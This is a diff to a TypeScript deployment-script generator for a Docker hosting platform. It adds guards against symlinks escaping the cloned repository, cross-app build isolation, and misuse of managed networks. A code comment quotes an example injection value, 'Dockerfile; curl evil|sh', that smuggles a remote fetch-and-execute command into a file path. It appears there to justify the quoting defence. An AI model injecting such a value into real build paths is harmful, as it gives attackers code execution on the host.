@@ -4,8 +4,12 @@
  * (clone + Nixpacks/Dockerfile build) sources, optional domain (Traefik + SSL).
  */
 
+import { hubComposeProject } from "../common/compose-members";
+import { imageLabelSteps } from "./image-label-guard";
+import { buildPolicyEnv, buildPolicyWriteSteps, cacheNamespaceArg, privateImageBuild } from "./build-isolation";
 import { isDockerfileApp } from "../applications/dockerfile-app";
-import { canonicalOptionValue } from "./docker-run-names";
+import { canonicalOptionValue, parseNetworkOpt } from "./docker-run-names";
+import { APP_REACHABLE_NETWORKS } from "./docker-options-safety";
 import { hostBindGuardSteps } from "./host-bind-guard";
 import { netRawFlags } from "./net-raw";
 import { SECRETS_ID_ARG, SECRET_ARG_FLAGS, isSecretBuildVar, secretMountSteps, secretsCacheId } from "./build-secret-args";
@@ -14,6 +18,7 @@ import { adoptedRecheck, networkGrantSteps, type NetworkGrantRef } from "./netwo
 import type { ComposeCarry } from "./compose-carry";
 import type { ComposePolicyStance } from "./compose-policy-rules";
 import { pullOrLocalSteps } from "./image-fallback";
+import { appHasImage, isForeignPrivate } from "./private-images";
 import { createHash } from "node:crypto";
 import { DB_NET } from "../databases/database-script"; // single source for the managed-DB network name
 import { injectableBuildArgs, looksSensitiveKey } from "./build-args";
@@ -344,6 +349,8 @@ export interface AppSpec {
   /** The enforcement stance of this app (see compose-policy-rules.ts): new app = strict; an existing app = its admin exceptions
    *  and the warning grace date. Absent = strict (the safe default). */
   composePolicy?: ComposePolicyStance;
+  /** Repositories only other projects are known to have a login for (private-images.ts). Set at dispatch: never part of the input fingerprint. */
+  foreignImageRepos?: string[];
   /** A COMPOSE app that an app move carried images for (durable: every deploy on that server, see compose-carry.ts): service -> the move-owned
    *  ref (`localhost/tugra-exact/app-<id>:<12 hex>`) its image sits under, and the ref the compose declared for it. The deploy layers a per-service override over the stack that runs each of those services
    *  from that ref with pulling off, so no shared ref (another app's `nginx:1.25`) is ever retagged and `pull_policy: always` cannot
@@ -398,6 +405,31 @@ export function dockerfileArgSteps(src: string, out: string, keys: string[]): st
     `rm -f ${shq(out)}`,
     `( umask 077; awk ${shq(prog)} ${shq(src)} > ${shq(out)} )`,
     `echo ${shq(`TUGRA: declared ${safe.length} build argument(s) in every stage of the Dockerfile: ${safe.join(", ")}`)}`,
+  ];
+}
+
+/**
+ * The Dockerfile of an untrusted clone must be a file OF the clone. A committed symlink, the file itself or a folder on its way
+ * (`docs -> /etc/tugra`), would otherwise have the agent read a file of the server as a Dockerfile and print it in the build log.
+ * Resolved the way the base directory is; a path that cannot be resolved stops the build. `cloneDir` is the repository root.
+ */
+export function dockerfileInCloneSteps(src: string, cloneDir: string): string[] {
+  return [
+    `TUGRA_DF=$(readlink -f ${shq(src)} 2>/dev/null || realpath ${shq(src)} 2>/dev/null) || TUGRA_DF=""`,
+    `if [ -z "$TUGRA_DF" ] || [ ! -f "$TUGRA_DF" ]; then echo "TUGRA: Dockerfile not found"; exit 1; fi`,
+    `case "$TUGRA_DF" in "$(cd ${shq(cloneDir)} && pwd -P)"/*) ;; *) echo "TUGRA: the Dockerfile resolves outside the repository - refusing to read it"; exit 1;; esac`,
+  ];
+}
+
+/**
+ * Nixpacks, Railpack and pack read the repository in the agent's own container (a version file, a manifest, their config) and print what they
+ * could not parse. So a committed symlink that reaches an existing file outside the clone stops the build; one that leads nowhere does not.
+ */
+export function builderSymlinkSteps(cloneDir: string): string[] {
+  const each = `root=$1; shift; for l do [ -e "$l" ] || continue; t=$(readlink -f "$l" 2>/dev/null) || t=$(realpath "$l" 2>/dev/null) || t=; case "$t/" in "$root"/*|/dev/null/) ;; *) echo "TUGRA: the symlink \${l#"$root"/} points outside the repository - refusing to build"; exit 7;; esac; done`;
+  return [
+    `TUGRA_CLONE=$(cd ${shq(cloneDir)} && pwd -P)`,
+    `if find "$TUGRA_CLONE" -type l -exec sh -c '${each}' _ "$TUGRA_CLONE" {} +; then :; else exit 1; fi`,
   ];
 }
 
@@ -1377,7 +1409,7 @@ export function buildDirLockSteps(appId: string, bid: string, waitSec: number = 
     `  for lk in /etc/tugra/builds/${appId}-*.lock; do`,
     `    [ -e "$lk" ] || continue`,
     `    [ "$lk" = "$TUGRA_LK" ] && continue`,
-    `    ( flock -n 9 || exit 0; [ "$lk" -ef /proc/self/fd/9 ] || exit 0; b="\${lk%.lock}"; rm -rf "$b" "$b.Dockerfile" "$b.args.Dockerfile" "$b.args.Dockerfile.dockerignore" "$b.plan.json" "$b.plan.json.tmp"; rm -f "$lk" ) 9>>"$lk" 2>/dev/null || true`,
+    `    ( flock -n 9 || exit 0; [ "$lk" -ef /proc/self/fd/9 ] || exit 0; b="\${lk%.lock}"; rm -rf "$b" "$b.Dockerfile" "$b.args.Dockerfile" "$b.args.Dockerfile.dockerignore" "$b.plan.json" "$b.plan.json.tmp" "$b.sources.json"; rm -f "$lk" ) 9>>"$lk" 2>/dev/null || true`,
     `  done`,
     `fi`,
   ];
@@ -1457,7 +1489,6 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
       ]
     : [];
   const secretFlags = secretKeys.map((k) => `--secret id=${k},src="$sd/bs_${k}" `).join("");
-  const buildKit = secretKeys.length ? "DOCKER_BUILDKIT=1 " : "";
   // Secrets stored while the app was a Dockerfile build, then the build pack changed: say so in the build log
   // instead of silently building without them (never fall back to --build-arg/--env — that would bake them in).
   const secretsIgnoredNote =
@@ -1492,6 +1523,11 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
       );
     }
     steps.push(...buildFlagNote(app));
+    if (app.buildType !== "DOCKERFILE" && app.buildType !== "STATIC") steps.push(...builderSymlinkSteps(bd));
+    // what this build may read of other apps (see build-isolation.ts); BuildKit is asked for by name, the old builder knows neither rule
+    const policy = `/etc/tugra/builds/${bid}.sources.json`;
+    const cacheNs = cacheNamespaceArg(app);
+    if (app.buildType !== "RAILPACK" && app.buildType !== "HEROKU") steps.push(...buildPolicyWriteSteps(app.id, policy, app.foreignImageRepos), `export ${buildPolicyEnv(policy)}DOCKER_BUILDKIT=1`);
     if (app.buildType === "DOCKERFILE") {
       // shq the -f path: dockerfilePath is caller/importer-supplied; unquoted it was a host-root shell
       // injection (e.g. `Dockerfile; curl evil|sh`). The `--` before each clone URL likewise stops a
@@ -1546,10 +1582,16 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
         ...(hasHidden && !secretKeys.length ? secretsDirPrelude() : []),
         ...injNote,
         ...inlineWrite,
+        ...(ip ? [] : dockerfileInCloneSteps(srcDf, bd)),
         ...argWrite,
         ...ignoreWrite,
         ...buildGuardSteps(version, app.buildDiskNeedBytes ?? undefined, app.markNonce ?? undefined, cgUniq, stableCgroupName(app.id)),
-        `${buildKit || (hasHidden ? "DOCKER_BUILDKIT=1 " : "")}docker build $TUGRA_CGP${nc}${targetFlag}${dfArgFlags}${commitArg}${secretFlags}${hasHidden ? SECRET_ARG_FLAGS : ""}-t ${tag} -f ${dfFlag} ${baseW}${inlineFail}`,
+        privateImageBuild(`docker build $TUGRA_CGP${nc}${targetFlag}${dfArgFlags}${commitArg}${secretFlags}${hasHidden ? SECRET_ARG_FLAGS : ""}${cacheNs}-t ${tag} -f ${dfFlag} ${baseW}`, {
+          appId: app.id,
+          policy,
+          foreignRepos: app.foreignImageRepos,
+          login: registryLoginPrelude(app.registryAuth),
+        }) + inlineFail,
       );
       if (tidy) steps.push(`rm -f ${tidy}`);
       steps.push(...buildMeasureSteps(tag, app.markNonce ?? undefined));
@@ -1579,7 +1621,7 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
         `printf %s ${shq(b64(staticNginxConf()))} | base64 -d > ${genNginx}`,
         ...(mounted ? [...secretsDirPrelude(), ...secretMountSteps(`${base}/Dockerfile.tugra`, mounted, [], hidden, { firstStageOnly: true })] : []),
         ...buildGuardSteps(version, app.buildDiskNeedBytes ?? undefined, app.markNonce ?? undefined, cgUniq, stableCgroupName(app.id)),
-        `${mounted ? "DOCKER_BUILDKIT=1 " : ""}docker build $TUGRA_CGP${nc}${flags}${app.buildCommand ? commitArg : ""}${mounted ? SECRET_ARG_FLAGS : ""}-t ${tag} -f ${mounted ? shq(mounted) : genDockerfile} ${baseW}${buildFailedTail(mounted ? `rm -f ${shq(mounted)}` : "")}`,
+        `docker build $TUGRA_CGP${nc}${flags}${app.buildCommand ? commitArg : ""}${mounted ? SECRET_ARG_FLAGS : ""}${cacheNs}-t ${tag} -f ${mounted ? shq(mounted) : genDockerfile} ${baseW}${buildFailedTail(mounted ? `rm -f ${shq(mounted)}` : "")}`,
         ...(mounted ? [`rm -f ${shq(mounted)}`, 'rm -f "$sd"/ba_*'] : []),
         ...buildMeasureSteps(tag, app.markNonce ?? undefined),
       );
@@ -1641,7 +1683,7 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
     // The image is built (and pushed); the clone is dead weight now. Reclaim the working tree + .git so a
     // build dir doesn't linger per GIT app between deploys (the next deploy re-clones anyway) or after an app
     // is deleted. Runs only on success — set -e aborts earlier on a build failure, leaving the tree to debug.
-    steps.push(`rm -rf ${bd}`);
+    steps.push(`rm -rf ${bd} ${policy}`);
     return steps;
   }
   // IMAGE: pull upstream (optionally authenticating), then snapshot to the tag.
@@ -1649,7 +1691,7 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
     ...registryLoginPrelude(app.registryAuth),
     // `-q` keeps the pull output to a single line so the TUGRA_DIGEST marker below can never be pushed
     // past the agent's 64KB head-capped output buffer by a large multi-layer image's progress noise.
-    ...pullOrLocalSteps(imageRef(app), { quiet: true }),
+    ...pullOrLocalSteps(imageRef(app), { quiet: true, copyIsOwn: isForeignPrivate(imageRef(app), app.foreignImageRepos) ? appHasImage(app.id, imageRef(app)) : null }),
     // Record the immutable upstream digest of what we just pulled (provenance + byte-exact rollback).
     // Best-effort + set-e-safe: a locally-loaded image with no RepoDigests just emits nothing.
     `TUGRA_D=$(docker inspect --format '{{index .RepoDigests 0}}' ${shq(imageRef(app))} 2>/dev/null || true)`,
@@ -1805,6 +1847,32 @@ function fitIfFlagged(app: AppSpec, script: string): string {
   return script;
 }
 
+/** The networks named by `--network` / `--net` in the app's Docker options (not a mode such as `none` or `bridge`). */
+function rawNetworks(app: AppSpec): string[] {
+  const t = tokenizeDockerOptions(app.dockerOptions);
+  const vals = t.flatMap((x, i) => {
+    const glued = /^(?:--network|--net)=([^]*)$/.exec(x);
+    return glued ? [glued[1]] : (x === "--network" || x === "--net") && t[i + 1] !== undefined ? [t[i + 1]] : [];
+  });
+  return [...new Set(vals.map((v) => parseNetworkOpt(v).target))].filter((n) => !/^(none|host|bridge|default|container:.*)$/.test(n));
+}
+
+/**
+ * Docker finds a network by its name or by any part of its id that is unique, so the name in the options says little about which one it is.
+ * What Docker resolves is judged by the rule of the options check: one of Tugra's own networks (the hub's, with its database, is one) is
+ * refused unless the instance owner opted the app in; the ones an app reaches by its settings are fine.
+ */
+function rawNetworkSteps(app: AppSpec): string[] {
+  if (app.allowPrivilegedDockerOptions) return [];
+  return rawNetworks(app).flatMap((n) => {
+    const shown = sayName(n);
+    return [
+      `TUGRA_RN=$(docker network inspect -f '{{.Name}} {{index .Labels "com.docker.compose.project"}}' ${shq(n)} 2>/dev/null) || { echo "TUGRA: the Docker network ${shown} in the Docker options does not exist on this server"; exit 1; }`,
+      `case "$TUGRA_RN" in ${[...APP_REACHABLE_NETWORKS].map((x) => `"${x} "*`).join("|")}) ;; tugra-*|tugra_*|*${shq(` ${hubComposeProject()}`)}) echo "TUGRA: ${shown} in the Docker options is a Tugra-managed network (the instance owner can allow it for this app)"; exit 1;; esac`,
+    ];
+  });
+}
+
 /** Ensure every network the container joins exists before it does (idempotent; tolerates a pruned or
  *  never-created network): the managed-DB network, the shared tugra-apps bridge, and any user networks. Empty
  *  for a routed app with no db link and no extra networks, so those scripts stay byte-identical. */
@@ -1822,6 +1890,7 @@ function dbNetPreludeFor(app: AppSpec): string[] {
         ? networkGrantSteps(n, app.networkGrants[n])
         : [`echo ${shq(`TUGRA: the network ${n} has no network grant for this project, so it was not attached`)}; exit 1`];
   return [
+    ...rawNetworkSteps(app),
     ...(app.dbNetwork ? make(DB_NET) : []), // first line byte-identical to the db-only form
     ...(plan.primary === APPS_NETWORK ? make(APPS_NETWORK) : []),
     ...plan.connect.filter((n) => n !== DB_NET).flatMap(make),
@@ -2239,6 +2308,7 @@ export function buildRunScript(app: AppSpec, version: string, build = true, noCa
     ...dbNetPreludeFor(app),
     ...certPreludeFor(app),
     ...hostBindGuardSteps(app),
+    ...(build ? imageLabelSteps(ref, { proxyLabels: app.allowProxyLabels, hubProject: hubComposeProject() }) : []),
     ...(build ? preDeploySteps(app, version) : []),
     // Rollback (build=false) re-runs a retained LOCAL image without rebuilding or pulling. If that tag was
     // removed from the host (an old blanket `docker system prune`, a manual `docker rmi`, disk pressure), the
@@ -2251,7 +2321,7 @@ export function buildRunScript(app: AppSpec, version: string, build = true, noCa
     ...(build ? [] : retagFromContainerLines(ref, [name, `${name}__prev`], "TUGRA_ROLLBACK")),
     ...(build
       ? []
-      : [`if ! docker image inspect ${ref} >/dev/null 2>&1; then echo "TUGRA_ROLLBACK: image ${ref} not found locally; keeping the running container"; exit 7; fi`]),
+      : [`if ! docker image inspect ${ref} >/dev/null 2>&1; then echo "TUGRA_ROLLBACK: image ${ref} not found locally; keeping the running container"; exit 7; fi`, ...imageLabelSteps(ref, { proxyLabels: app.allowProxyLabels, hubProject: hubComposeProject() })]),
     ...gracefulStopLines(app, name),
     `docker rm -f ${name} 2>/dev/null || true`, // still the guaranteed remover
     runContainerArgs(app, version, name),
@@ -2570,6 +2640,7 @@ export function buildRollingDeployScript(
     ...dbNetPreludeFor(app),
     ...certPreludeFor(app),
     ...hostBindGuardSteps(app),
+    ...imageLabelSteps(runTag(app, version), { proxyLabels: app.allowProxyLabels, hubProject: hubComposeProject() }),
     ...(build ? preDeploySteps(app, version) : []),
     `docker rm -f ${rollout} 2>/dev/null || true`, // clear any stale rollout
     runContainerArgs(rApp, version, rollout, { noAliases: true }),
@@ -2717,6 +2788,7 @@ export function buildRecreateDeployScript(
     ...dbNetPreludeFor(app),
     ...certPreludeFor(app),
     ...hostBindGuardSteps(app),
+    ...imageLabelSteps(runTag(app, version), { proxyLabels: app.allowProxyLabels, hubProject: hubComposeProject() }),
     ...(build ? preDeploySteps(app, version) : []),
     ...gracefulStopLines(app, canonical),
     `docker rm -f ${canonical} 2>/dev/null || true`, // stop old (brief downtime begins)
@@ -3290,6 +3362,6 @@ export function buildRemoveScript(app: { id: string; inlineDockerfile?: string |
     ),
     // Reclaim any leftover build working tree + Nixpacks plan (GIT apps clone into /etc/tugra/builds/<id>);
     // nothing references these once the app is gone, so they'd otherwise be orphaned on disk forever.
-    `rm -rf /etc/tugra/builds/${app.id} /etc/tugra/builds/${app.id}.plan.json${app.inlineDockerfile ? ` /etc/tugra/builds/${app.id}.Dockerfile` : ""}`,
+    `rm -rf /etc/tugra/builds/${app.id} /etc/tugra/builds/${app.id}.plan.json /etc/tugra/builds/${app.id}.sources.json${app.inlineDockerfile ? ` /etc/tugra/builds/${app.id}.Dockerfile` : ""}`,
   ].join("\n");
 }
